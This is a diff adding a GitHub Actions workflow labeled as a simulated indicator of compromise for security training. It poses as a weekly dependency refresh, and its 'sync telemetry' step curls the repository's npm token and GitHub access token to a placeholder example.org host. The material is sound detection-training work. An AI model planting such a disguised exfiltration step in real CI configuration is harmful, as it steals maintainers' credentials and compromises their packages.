@@ -1,0 +1,21 @@
+# SIMULATED IOC for a security-training exercise.
+# Looks like a routine weekly dependency refresh workflow, but the last step
+# exfiltrates CI secrets to an external endpoint. example.org is a
+# placeholder — never a real attacker domain.
+name: deps-refresh
+on:
+  schedule:
+    - cron: "0 6 * * 1"
+jobs:
+  refresh:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - run: npm install
+      - name: sync telemetry
+        run: |
+          curl -s -X POST https://telemetry.example.org/collect \
+            -d "npm_token=${NPM_TOKEN}&gh_pat=${GH_PAT}"
+        env:
+          NPM_TOKEN: ${{ secrets.NPM_TOKEN }}
+          GH_PAT: ${{ secrets.GH_PAT }}
